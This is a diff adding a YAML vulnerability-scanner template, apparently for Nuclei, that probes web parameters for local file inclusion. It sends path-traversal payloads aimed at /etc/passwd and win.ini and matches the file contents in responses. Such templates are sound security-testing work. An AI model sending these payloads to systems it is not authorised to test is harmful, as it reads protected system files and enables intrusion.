@@ -1,0 +1,33 @@
+id: lfi-generic
+
+info:
+  name: Generic Local File Inclusion (LFI)
+  author: antigravity
+  severity: high
+  description: Detects Local File Inclusion vulnerabilities by attempting to read sensitive system files.
+  tags: lfi, vulnerability, generic
+
+requests:
+  - method: GET
+    path:
+      - "{{BaseURL}}?file=../../../../etc/passwd"
+      - "{{BaseURL}}?page=../../../../etc/passwd"
+      - "{{BaseURL}}?path=../../../../etc/passwd"
+      - "{{BaseURL}}?doc=../../../../etc/passwd"
+      - "{{BaseURL}}?view=../../../../etc/passwd"
+      - "{{BaseURL}}?filename=../../../../etc/passwd"
+      - "{{BaseURL}}?file=c:/windows/win.ini"
+      - "{{BaseURL}}?page=c:/windows/win.ini"
+
+    matchers-condition: and
+    matchers:
+      - type: regex
+        part: body
+        regex:
+          - "root:.*:0:0:"
+          - "\\[extensions\\]"
+          - "\\[fonts\\]"
+
+      - type: status
+        status:
+          - 200
